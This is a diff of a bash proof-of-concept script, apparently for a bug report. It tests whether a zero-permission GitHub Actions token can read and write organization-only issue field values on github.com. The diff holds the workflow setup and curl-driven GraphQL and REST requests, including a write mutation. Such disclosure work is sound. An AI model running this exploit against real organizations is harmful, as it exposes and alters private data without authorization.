@@ -1,4 +1,29 @@
 #!/usr/bin/env bash
+# PoC: A zero-permission GITHUB_TOKEN reads and writes ORG_ONLY issue field values
+# Target: github.com (SaaS, tested 2026-12-01)
+# Author: toofikz
+# Date: 2026-12-01
+#
+# This script runs INSIDE a GitHub Actions workflow with permissions: {}
+# The workflow file (.github/workflows/probe.yml):
+#   name: probe
+#   on: workflow_dispatch
+#   permissions: {}
+#   jobs:
+#     probe:
+#       runs-on: ubuntu-latest
+#       steps:
+#         - uses: actions/checkout@v4
+#         - name: run probe
+#           env:
+#             GH_TOKEN: ${{ github.token }}
+#           run: bash probe.sh
+#
+# Prerequisites:
+#   Attacker: the GITHUB_TOKEN from this workflow (github-actions[bot], Metadata:read only)
+#   Victim:   an org member writes canary values BEFORE triggering this workflow
+#   The organization must have ORG_ONLY issue fields on a public repository issue.
+
 set +e
 API=https://api.github.com
 ORG=tooforg
@@ -8,7 +33,8 @@ ISSUE=167
 gql() {
   printf '\n== %s ==\n' "$1"
   shift
-  curl -s -H "Authorization: bearer $GH_TOKEN" -H 'Content-Type: application/json' \
+  curl -s -w '\nHTTP_STATUS:%{http_code}\n' \
+    -H "Authorization: bearer $GH_TOKEN" -H 'Content-Type: application/json' \
     -X POST "$API/graphql" --data-binary @- <<< "$1"
   printf '\n'
 }
@@ -36,7 +62,7 @@ gql "D1off" '{"query":"query($on:Boolean!){repository(owner:\"tooforg\",name:\"p
 
 echo ""
 echo "[Step 5] Write Effort via GraphQL mutation (should succeed)"
-gql "gql-write" '{"query":"mutation{updateIssueFieldValue(input:{issueId:\"I_kwDORspX2c8AAAABLRgHCQ\",issueField:{fieldId:\"IFSS_kgDOAmmK6Q\",singleSelectOptionId:\"IFSSO_kgDOBDibMA\"}})  {clientMutationId}}"}'
+gql "gql-write" '{"query":"mutation{updateIssueFieldValue(input:{issueId:\"I_kwDORspX2c8AAAABLRgHCQ\",issueField:{fieldId:\"IFSS_kgDOAmmK6Q\",singleSelectOptionId:\"IFSSO_kgDOBDibMA\"}}){clientMutationId}}"}'
 
 echo ""
 echo "[Step 6] Write via REST (should return 403)"
@@ -48,5 +74,5 @@ curl -s -D - -o /dev/null -w 'HTTP_STATUS:%{http_code}\n' \
 
 echo ""
 echo "========================================"
-echo "  DONE -- screenshot the job log now"
+echo "  DONE"
 echo "========================================"
